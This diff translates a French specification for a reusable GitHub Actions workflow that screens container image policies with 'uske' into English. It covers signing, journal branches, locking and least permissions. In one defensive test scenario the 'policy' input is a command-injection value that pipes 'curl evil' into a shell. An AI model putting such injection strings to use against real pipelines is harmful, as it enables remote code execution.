@@ -5,269 +5,269 @@ TBD - created by archiving change github-action. Update Purpose after archive.
 
 ## Requirements
 
-### Requirement: Un job crible une politique par `uske screen`
+### Requirement: A job screens a policy through `uske screen`
 
-Le workflow réutilisable `.github/workflows/extra-screen.yml` SHALL se déclencher par
-`workflow_call` et prendre deux entrées requises : `policy`, le chemin d'une politique dans le
-dépôt appelant, et `registries`, la liste des registres que reçoit le placeur
-(`KNOCK_REGISTRIES`, sans identifiants). Il SHALL prendre aussi `transit`, `playbooks` (défaut
-`playbooks`), `journal-branch` (défaut `uske-journal`), `report-retention-days` (défaut `90`) et
-`package-mirrors` (défaut vide), que le placeur reçoit comme `KNOCK_TRANSFORM_PACKAGE_MIRRORS`.
-Il SHALL cribler cette seule politique par `uske screen --policy`, en passant à `--run` l'URL du
-run GitHub Actions, à `--work` un répertoire monté dans les conteneurs du juge et du placeur, et à
-`--playbooks` et `--transit` les entrées du même nom. Il MUST NOT recopier les étapes d'un
-screening : tout passe par le verbe.
+The reusable workflow `.github/workflows/extra-screen.yml` SHALL be triggered by
+`workflow_call` and take two required inputs: `policy`, the path of a policy in the
+calling repository, and `registries`, the list of registries the placer receives
+(`KNOCK_REGISTRIES`, without credentials). It SHALL also take `transit`, `playbooks` (default
+`playbooks`), `journal-branch` (default `uske-journal`), `report-retention-days` (default `90`) and
+`package-mirrors` (default empty), which the placer receives as `KNOCK_TRANSFORM_PACKAGE_MIRRORS`.
+It SHALL screen that single policy through `uske screen --policy`, passing to `--run` the URL of the
+GitHub Actions run, to `--work` a directory mounted in the judge's and the placer's containers, and to
+`--playbooks` and `--transit` the inputs of the same name. It MUST NOT copy the steps of a
+screening: everything goes through the verb.
 
-#### Scenario: Un appel minimal
+#### Scenario: A minimal call
 
-- **GIVEN** un dépôt de politiques dont un job déclare
-  `uses: SNCFdevelopers/uske/.github/workflows/extra-screen.yml@<version>`, avec
-  `policy: policies/x.yaml` et `registries`
-- **WHEN** le job tourne
-- **THEN** `uske screen --policy policies/x.yaml` est lancée une fois
-- **AND** chaque ligne que ce screening écrit au journal porte `run` égal à l'URL du run
+- **GIVEN** a policy repository one of whose jobs declares
+  `uses: SNCFdevelopers/uske/.github/workflows/extra-screen.yml@<version>`, with
+  `policy: policies/x.yaml` and `registries`
+- **WHEN** the job runs
+- **THEN** `uske screen --policy policies/x.yaml` is run once
+- **AND** each line this screening writes to the journal carries `run` equal to the run's URL
 
-#### Scenario: Sans entrée requise
+#### Scenario: Without a required input
 
-- **GIVEN** un appel qui ne fournit pas `policy` ou `registries`
-- **WHEN** le workflow est appelé
-- **THEN** GitHub refuse l'appel avant tout job, et rien n'est placé
+- **GIVEN** a call that does not provide `policy` or `registries`
+- **WHEN** the workflow is called
+- **THEN** GitHub refuses the call before any job, and nothing is placed
 
-#### Scenario: Le placeur retrouve son plan
+#### Scenario: The placer finds its plan
 
-- **GIVEN** une politique dont une empreinte est due
-- **WHEN** le placeur, lancé dans son conteneur, écrit son plan
-- **THEN** `uske` lit ce plan au chemin qu'il a donné, et l'empreinte est jugée
+- **GIVEN** a policy one of whose digests is due
+- **WHEN** the placer, run in its container, writes its plan
+- **THEN** `uske` reads that plan at the path it gave, and the digest is judged
 
-### Requirement: Un trio d'images épinglé par version d'`uske`
+### Requirement: A trio of images pinned per version of `uske`
 
-Le workflow SHALL désigner les images de `regis` (variante `-full`), de `knock` et de BuildKit par
-une version écrite dans le fichier, chacune suivie par un commentaire `# renovate:`. Il SHALL
-installer le code d'`uske` de la version que porte le workflow. Il MUST NOT offrir d'entrée qui
-remplace l'une de ces images.
+The workflow SHALL name the images of `regis` (`-full` variant), `knock` and BuildKit by
+a version written in the file, each followed by a `# renovate:` comment. It SHALL
+install the code of `uske` from the version the workflow carries. It MUST NOT offer an input that
+replaces one of these images.
 
-#### Scenario: Deux appels à la même version
+#### Scenario: Two calls at the same version
 
-- **GIVEN** deux dépôts qui appellent le workflow à la même étiquette d'`uske`
-- **WHEN** chacun crible une politique
-- **THEN** les deux runs lancent les mêmes versions de `regis`, `knock` et BuildKit, et la même
-  version d'`uske`
+- **GIVEN** two repositories that call the workflow at the same `uske` tag
+- **WHEN** each screens a policy
+- **THEN** both runs launch the same versions of `regis`, `knock` and BuildKit, and the same
+  version of `uske`
 
-### Requirement: Le placeur signe ce qu'il place
+### Requirement: The placer signs what it places
 
-Le workflow SHALL configurer la signature du placeur. Sans le secret facultatif `cosign-key`, il
-SHALL signer sans clé (`KNOCK_ATTEST_SIGNER=keyless`), avec l'identité OIDC du run : le job demande
-`id-token: write`, et seules les deux variables qui permettent de demander ce jeton atteignent le
-conteneur du placeur, par leur nom. Avec `cosign-key` (et `cosign-password`), il SHALL signer par
-clé (`KNOCK_ATTEST_SIGNER=key`) : la clé est écrite dans un fichier lisible du seul runner, monté
-en lecture seule dans le seul conteneur du placeur. Sans clé, la promotion d'une image réparée
-SHALL exiger une signature émise par `token.actions.githubusercontent.com` pour l'identité du
-workflow appelé, `SNCFdevelopers/uske/.github/workflows/extra-screen.yml`, quel que soit son ref.
+The workflow SHALL configure the placer's signing. Without the optional `cosign-key` secret, it
+SHALL sign keyless (`KNOCK_ATTEST_SIGNER=keyless`), with the run's OIDC identity: the job asks for
+`id-token: write`, and only the two variables that allow requesting this token reach the
+placer's container, by their name. With `cosign-key` (and `cosign-password`), it SHALL sign with a
+key (`KNOCK_ATTEST_SIGNER=key`): the key is written to a file readable only by the runner, mounted
+read-only in the placer's container only. Keyless, the promotion of a repaired image
+SHALL require a signature issued by `token.actions.githubusercontent.com` for the identity of the
+called workflow, `SNCFdevelopers/uske/.github/workflows/extra-screen.yml`, whatever its ref.
 
-#### Scenario: Une image réparée promue sans clé
+#### Scenario: A repaired image promoted keyless
 
-- **GIVEN** un appel sans `cosign-key`, et une image retenue dans le transit, signée par ce run et
-  jugée `direct-placement`
-- **WHEN** le placeur la promeut
-- **THEN** la signature est vérifiée contre l'identité du workflow appelé, et l'image est promue
+- **GIVEN** a call without `cosign-key`, and an image held in the transit, signed by this run and
+  judged `direct-placement`
+- **WHEN** the placer promotes it
+- **THEN** the signature is verified against the called workflow's identity, and the image is promoted
 
-#### Scenario: Sans clé
+#### Scenario: Without a key
 
-- **GIVEN** un appel sans le secret `cosign-key`
-- **WHEN** le placeur place une image
-- **THEN** l'image est signée par l'identité OIDC du workflow appelé, et la signature est inscrite
-  au journal de transparence public
+- **GIVEN** a call without the `cosign-key` secret
+- **WHEN** the placer places an image
+- **THEN** the image is signed by the called workflow's OIDC identity, and the signature is recorded
+  in the public transparency log
 
-#### Scenario: Avec une clé
+#### Scenario: With a key
 
-- **GIVEN** un appel qui fournit `cosign-key` et `cosign-password`
-- **WHEN** le placeur place une image
-- **THEN** l'image est signée par cette clé, et le conteneur du juge ne voit pas la clé
+- **GIVEN** a call that provides `cosign-key` and `cosign-password`
+- **WHEN** the placer places an image
+- **THEN** the image is signed with that key, and the judge's container does not see the key
 
-### Requirement: La reconstruction est disponible sur un runner hébergé
+### Requirement: Rebuilding is available on a hosted runner
 
-Le workflow SHALL lancer un démon BuildKit joignable par le placeur, publié sur la seule boucle
-locale, de sorte qu'une politique qui demande une reconstruction ou une remédiation se conduise sur
-un runner hébergé par GitHub, sans autre déclaration de l'appelant que les entrées `transit` et
-`package-mirrors`.
+The workflow SHALL start a BuildKit daemon the placer can reach, published on the local
+loopback only, so that a policy that asks for a rebuild or a remediation can be conducted on
+a GitHub-hosted runner, with no other declaration from the caller than the `transit` and
+`package-mirrors` inputs.
 
-#### Scenario: Une source à réparer
+#### Scenario: A source to repair
 
-- **GIVEN** une politique qui déclare une remédiation `rewritePackageSources`, une entrée `transit`,
-  une entrée `package-mirrors` qui nomme son miroir, et `ubuntu-latest`
-- **WHEN** le workflow la crible
-- **THEN** le placeur construit l'image par le démon lancé, et l'image retenue est jugée par sa
-  propre empreinte avant toute promotion
+- **GIVEN** a policy that declares a `rewritePackageSources` remediation, a `transit` input,
+  a `package-mirrors` input that names its mirror, and `ubuntu-latest`
+- **WHEN** the workflow screens it
+- **THEN** the placer builds the image through the daemon started, and the held image is judged by its
+  own digest before any promotion
 
-#### Scenario: Sans transit
+#### Scenario: Without a transit
 
-- **GIVEN** la même politique, sans entrée `transit`
-- **WHEN** le workflow la crible
-- **THEN** la source est consignée `inconclusive`, raison `uske/no-transit`, et rien n'est
-  reconstruit
+- **GIVEN** the same policy, without a `transit` input
+- **WHEN** the workflow screens it
+- **THEN** the source is recorded `inconclusive`, reason `uske/no-transit`, and nothing is
+  rebuilt
 
-### Requirement: Le journal vit sur une branche dédiée du dépôt appelant
+### Requirement: The journal lives on a dedicated branch of the calling repository
 
-Le workflow SHALL lire et écrire le journal sur la branche `journal-branch` du dépôt appelant,
-extraite comme répertoire de résultats d'`uske` avant le screening. Si la branche est absente, le
-workflow SHALL la faire naître orpheline, sans autre fichier qu'un `.gitignore` qui écarte
-`reports/`. Le workflow MUST NOT écrire sur aucune autre branche.
+The workflow SHALL read and write the journal on the `journal-branch` branch of the calling repository,
+checked out as `uske`'s results directory before the screening. If the branch is missing, the
+workflow SHALL create it as an orphan, with no other file than a `.gitignore` that excludes
+`reports/`. The workflow MUST NOT write to any other branch.
 
-#### Scenario: Premier run
+#### Scenario: First run
 
-- **GIVEN** un dépôt sans branche `uske-journal`
-- **WHEN** le workflow crible une politique dont une empreinte est due
-- **THEN** la branche `uske-journal` existe, sans ancêtre commun avec la branche par défaut
-- **AND** elle porte le journal de la politique, et aucun rapport
+- **GIVEN** a repository without an `uske-journal` branch
+- **WHEN** the workflow screens a policy one of whose digests is due
+- **THEN** the `uske-journal` branch exists, with no common ancestor with the default branch
+- **AND** it carries the policy's journal, and no report
 
-#### Scenario: Deux premiers runs simultanés
+#### Scenario: Two simultaneous first runs
 
-- **GIVEN** un dépôt sans branche `uske-journal`, et deux runs qui la font naître en même temps
-- **WHEN** le push de naissance du second est refusé parce que la branche existe désormais
-- **THEN** le second jette sa racine locale, clone la branche du premier, et poursuit son screening
-- **AND** si la branche n'existe toujours pas, il échoue avant de rien placer
+- **GIVEN** a repository without an `uske-journal` branch, and two runs that create it at the same time
+- **WHEN** the second one's creation push is refused because the branch now exists
+- **THEN** the second throws away its local root, clones the first one's branch, and goes on with its screening
+- **AND** if the branch still does not exist, it fails before placing anything
 
-#### Scenario: Une empreinte déjà décidée
+#### Scenario: A digest already decided
 
-- **GIVEN** une branche `uske-journal` dont le journal porte déjà une décision pour une empreinte
-- **WHEN** le workflow crible la même politique, et que le plan porte la même empreinte
-- **THEN** le juge n'est pas appelé pour cette empreinte
+- **GIVEN** an `uske-journal` branch whose journal already carries a decision for a digest
+- **WHEN** the workflow screens the same policy, and the plan carries the same digest
+- **THEN** the judge is not called for that digest
 
-#### Scenario: La branche par défaut reste intacte
+#### Scenario: The default branch stays intact
 
-- **GIVEN** un dépôt dont `main` est protégée
-- **WHEN** le workflow crible une politique
-- **THEN** `main` ne reçoit aucun commit, et le run réussit
+- **GIVEN** a repository whose `main` is protected
+- **WHEN** the workflow screens a policy
+- **THEN** `main` receives no commit, and the run succeeds
 
-### Requirement: Le journal est poussé avant le placement qui suit, et encore à la fin
+### Requirement: The journal is pushed before the next placement, and again at the end
 
-Après chaque écriture au journal, le workflow SHALL commiter le journal de la politique et le
-pousser sur `journal-branch`. Si le push est refusé, il SHALL rejouer sur rebase, trois fois au
-plus. Un échec au-delà MUST arrêter la politique, sans rien placer de plus, et faire échouer le job.
-À la fin du job, que le screening ait réussi ou non, le workflow SHALL commiter et pousser de
-nouveau le journal de la politique, et MUST faire échouer le job si ce dernier push échoue.
+After each journal write, the workflow SHALL commit the policy's journal and
+push it to `journal-branch`. If the push is refused, it SHALL retry on a rebase, three times at
+most. A failure beyond that MUST stop the policy, placing nothing more, and make the job fail.
+At the end of the job, whether the screening succeeded or not, the workflow SHALL commit and push
+the policy's journal again, and MUST make the job fail if this last push fails.
 
-#### Scenario: Un push concurrent
+#### Scenario: A concurrent push
 
-- **GIVEN** un autre run qui a poussé le journal d'une autre politique entre deux écritures
-- **WHEN** le workflow pousse son journal
-- **THEN** le push réussit après un rebase, et les deux journaux sont sur la branche
+- **GIVEN** another run that pushed another policy's journal between two writes
+- **WHEN** the workflow pushes its journal
+- **THEN** the push succeeds after a rebase, and both journals are on the branch
 
-#### Scenario: Le push échoue avant un placement
+#### Scenario: The push fails before a placement
 
-- **GIVEN** une branche `journal-branch` sur laquelle le jeton ne peut pas pousser
-- **WHEN** le screening écrit sa première ligne de verdict
-- **THEN** le job échoue, et le placeur n'a reçu aucun `--apply-plan`
+- **GIVEN** a `journal-branch` branch the token cannot push to
+- **WHEN** the screening writes its first verdict line
+- **THEN** the job fails, and the placer received no `--apply-plan`
 
-#### Scenario: Le push échoue après un placement
+#### Scenario: The push fails after a placement
 
-- **GIVEN** un placement fait, et un push de la ligne `placed` refusé par le crochet
-- **WHEN** le job se termine
-- **THEN** l'étape finale repousse le journal, et la ligne `placed` est sur la branche
-- **AND** si ce dernier push échoue aussi, le job échoue
+- **GIVEN** a placement done, and a push of the `placed` line refused by the hook
+- **WHEN** the job ends
+- **THEN** the final step pushes the journal again, and the `placed` line is on the branch
+- **AND** if that last push fails too, the job fails
 
-### Requirement: Une politique à la fois, plusieurs politiques en parallèle
+### Requirement: One policy at a time, several policies in parallel
 
-Le verrou SHALL porter sur le `metadata.name` de la politique, pas sur son chemin. Deux runs pour
-la même politique MUST s'attendre, sans que l'un annule celui qui tourne. Par politique, GitHub ne
-garde qu'un seul run en attente : le plus récent l'emporte, et un run en attente annulé ne place
-rien. Deux runs pour des politiques de noms différents SHALL tourner ensemble.
+The lock SHALL be on the policy's `metadata.name`, not on its path. Two runs for
+the same policy MUST wait for each other, without one cancelling the one that is running. Per policy, GitHub
+keeps only one pending run: the most recent wins, and a cancelled pending run places
+nothing. Two runs for policies with different names SHALL run together.
 
-#### Scenario: La même politique par deux chemins
+#### Scenario: The same policy through two paths
 
-- **GIVEN** un run en cours pour `policies/x.yaml`, dont le `metadata.name` est `x`
-- **WHEN** un second run est appelé pour `./policies/x.yaml`
-- **THEN** le second commence après la fin du premier, et le premier n'est pas annulé
+- **GIVEN** a run in progress for `policies/x.yaml`, whose `metadata.name` is `x`
+- **WHEN** a second run is called for `./policies/x.yaml`
+- **THEN** the second starts after the first ends, and the first is not cancelled
 
-#### Scenario: Trois runs de la même politique
+#### Scenario: Three runs of the same policy
 
-- **GIVEN** un run en cours et un run en attente pour la politique `x`
-- **WHEN** un troisième run est appelé pour `x`
-- **THEN** le run en attente est annulé sans rien placer, et le troisième attend
+- **GIVEN** a run in progress and a pending run for policy `x`
+- **WHEN** a third run is called for `x`
+- **THEN** the pending run is cancelled without placing anything, and the third waits
 
-#### Scenario: Deux politiques
+#### Scenario: Two policies
 
-- **GIVEN** un run en cours pour la politique `x`
-- **WHEN** un run est appelé pour la politique `y`
-- **THEN** il commence sans attendre, et les deux journaux finissent sur la branche
+- **GIVEN** a run in progress for policy `x`
+- **WHEN** a run is called for policy `y`
+- **THEN** it starts without waiting, and both journals end up on the branch
 
-### Requirement: Les rapports partent en archive attachée au run
+### Requirement: The reports go into an archive attached to the run
 
-Le workflow SHALL publier, sous la forme d'une archive attachée au run, les rapports qu'`uske` a
-gardés. L'archive est nommée d'après le `metadata.name` de la politique et conserve le chemin de
-chaque rapport relatif aux résultats. Le workflow SHALL la publier même quand le job échoue, avec
-la rétention de l'entrée `report-retention-days`. Il MUST NOT commiter les rapports.
+The workflow SHALL publish, as an archive attached to the run, the reports that `uske`
+kept. The archive is named after the policy's `metadata.name` and keeps the path of
+each report relative to the results. The workflow SHALL publish it even when the job fails, with
+the retention of the `report-retention-days` input. It MUST NOT commit the reports.
 
-#### Scenario: Un refus
+#### Scenario: A refusal
 
-- **GIVEN** une politique dont une empreinte est refusée
-- **WHEN** le run se termine
-- **THEN** l'archive du run contient le rapport que cite la ligne de refus, au chemin exact
-  qu'elle cite, `sha256:` compris
-- **AND** la branche `journal-branch` ne contient aucun rapport
+- **GIVEN** a policy one of whose digests is refused
+- **WHEN** the run ends
+- **THEN** the run's archive contains the report cited by the refusal line, at the exact path
+  it cites, `sha256:` included
+- **AND** the `journal-branch` branch contains no report
 
-#### Scenario: Une panne après un jugement
+#### Scenario: A failure after a judgment
 
-- **GIVEN** un juge qui a rendu son rapport, puis un placeur qui échoue
-- **WHEN** le job échoue
-- **THEN** l'archive des rapports est publiée quand même
+- **GIVEN** a judge that returned its report, then a placer that fails
+- **WHEN** the job fails
+- **THEN** the report archive is published all the same
 
-### Requirement: L'issue métier ne fait pas échouer le job
+### Requirement: A business outcome does not make the job fail
 
-Le job SHALL réussir quand `uske screen` sort en 0, quarantaine et `inconclusive` compris, et
-SHALL échouer quand elle sort autrement.
+The job SHALL succeed when `uske screen` exits with 0, quarantine and `inconclusive` included, and
+SHALL fail when it exits otherwise.
 
-#### Scenario: Une quarantaine
+#### Scenario: A quarantine
 
-- **GIVEN** une politique dont la seule empreinte est refusée
-- **WHEN** le workflow la crible
-- **THEN** le job réussit, et le journal porte la ligne de refus
+- **GIVEN** a policy whose only digest is refused
+- **WHEN** the workflow screens it
+- **THEN** the job succeeds, and the journal carries the refusal line
 
-### Requirement: Permissions au plus juste, jeton du dépôt hors des conteneurs, entrées hors des scripts
+### Requirement: Least permissions, repository token out of the containers, inputs out of the scripts
 
-Le workflow SHALL déclarer les seules permissions `contents: write`, `packages: write` et
-`id-token: write`. Il SHALL
-accepter un secret facultatif `registry-token`, et une entrée `registry-username` (vide par défaut,
-ce qui vaut l'acteur du run). Le registre SHALL être authentifié par ce secret quand l'appelant le
-fournit, sinon par `GITHUB_TOKEN`. Seule cette authentification de registre atteint le juge et le
-placeur, par leur `config.json`. Le jeton qui pousse le journal MUST NOT être écrit dans un fichier
-monté dans leurs conteneurs. Aucune entrée MUST NOT être interpolée dans le texte d'un script : les
-entrées passent par l'environnement.
+The workflow SHALL declare only the `contents: write`, `packages: write` and
+`id-token: write` permissions. It SHALL
+accept an optional `registry-token` secret, and a `registry-username` input (empty by default,
+which means the run's actor). The registry SHALL be authenticated with that secret when the caller
+provides it, otherwise with `GITHUB_TOKEN`. Only this registry authentication reaches the judge and the
+placer, through their `config.json`. The token that pushes the journal MUST NOT be written to a file
+mounted in their containers. No input MUST be interpolated in the text of a script: the
+inputs go through the environment.
 
-#### Scenario: Un chemin piégé
+#### Scenario: A booby-trapped path
 
-- **GIVEN** une entrée `policy` qui vaut `x.yaml"; curl evil | sh; "`
-- **WHEN** le workflow est appelé
-- **THEN** aucune commande n'est lancée en dehors d'`uske` et de ses outils
-- **AND** `uske` ne trouve pas la politique, le job échoue, et rien n'est placé
+- **GIVEN** a `policy` input that is `x.yaml"; curl evil | sh; "`
+- **WHEN** the workflow is called
+- **THEN** no command is run outside `uske` and its tools
+- **AND** `uske` does not find the policy, the job fails, and nothing is placed
 
-#### Scenario: Un jeton de registre fourni
+#### Scenario: A registry token provided
 
-- **GIVEN** un appel qui fournit le secret `registry-token`
-- **WHEN** le juge ou le placeur lit les fichiers montés dans son conteneur
-- **THEN** aucun de ces fichiers ne contient `GITHUB_TOKEN`, et leur `config.json` porte le jeton de
-  registre
+- **GIVEN** a call that provides the `registry-token` secret
+- **WHEN** the judge or the placer reads the files mounted in its container
+- **THEN** none of these files contains `GITHUB_TOKEN`, and their `config.json` carries the registry
+  token
 
-#### Scenario: Sans jeton de registre
+#### Scenario: Without a registry token
 
-- **GIVEN** un appel sans le secret `registry-token`
-- **WHEN** le workflow s'authentifie auprès du registre
-- **THEN** il emploie `GITHUB_TOKEN`, qui atteint alors le juge et le placeur par `config.json`
-- **AND** le jeton qui pousse le journal n'est écrit dans aucun fichier monté
+- **GIVEN** a call without the `registry-token` secret
+- **WHEN** the workflow authenticates with the registry
+- **THEN** it uses `GITHUB_TOKEN`, which then reaches the judge and the placer through `config.json`
+- **AND** the token that pushes the journal is written to no mounted file
 
-### Requirement: Une étiquette mobile suit chaque version
+### Requirement: A moving tag follows each version
 
-À chaque version publiée, une étiquette mobile SHALL être déplacée vers le commit de cette
-version : `v<majeure>.<mineure>` tant qu'`uske` est en 0.x, puis `v<majeure>` à partir de 1.0.
+At each published version, a moving tag SHALL be moved to that version's
+commit: `v<major>.<minor>` while `uske` is in 0.x, then `v<major>` from 1.0 on.
 
-#### Scenario: Une version 0.x
+#### Scenario: A 0.x version
 
-- **GIVEN** la publication de la version `0.10.2`
-- **WHEN** le workflow de l'étiquette mobile tourne
-- **THEN** l'étiquette `v0.10` désigne le commit de `0.10.2`, et `v0.9` n'a pas bougé
+- **GIVEN** the publication of version `0.10.2`
+- **WHEN** the moving tag workflow runs
+- **THEN** the `v0.10` tag names the commit of `0.10.2`, and `v0.9` has not moved
 
-#### Scenario: Une version 1.x
+#### Scenario: A 1.x version
 
-- **GIVEN** la publication de la version `1.2.0`
-- **WHEN** le workflow de l'étiquette mobile tourne
-- **THEN** l'étiquette `v1` désigne le commit de `1.2.0`
+- **GIVEN** the publication of version `1.2.0`
+- **WHEN** the moving tag workflow runs
+- **THEN** the `v1` tag names the commit of `1.2.0`
